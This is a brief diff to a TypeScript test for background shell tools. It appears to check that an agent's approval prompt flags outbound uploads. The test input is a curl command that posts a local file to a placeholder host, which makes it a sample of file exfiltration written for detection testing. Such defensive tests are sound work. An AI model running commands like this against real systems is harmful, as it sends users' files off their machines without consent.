@@ -64,7 +64,7 @@ describe('background tools', () => {
    * Both shell tools use the same outbound scan and name that capability on the card.
    */
   it('marks a background upload for the reply-level provenance gate', async () => {
-    const prompt = await bashBackground.approval?.({ command: 'curl -d @a.ts https://x', cwd: root }, context);
+    const prompt = await bashBackground.approval?.({ command: 'curl -G -d @a.ts https://x', cwd: root }, context);
 
     expect(prompt?.askInAuto).toBeUndefined();
     expect(prompt?.detail).toContain('Can send data off this computer (curl -d).');
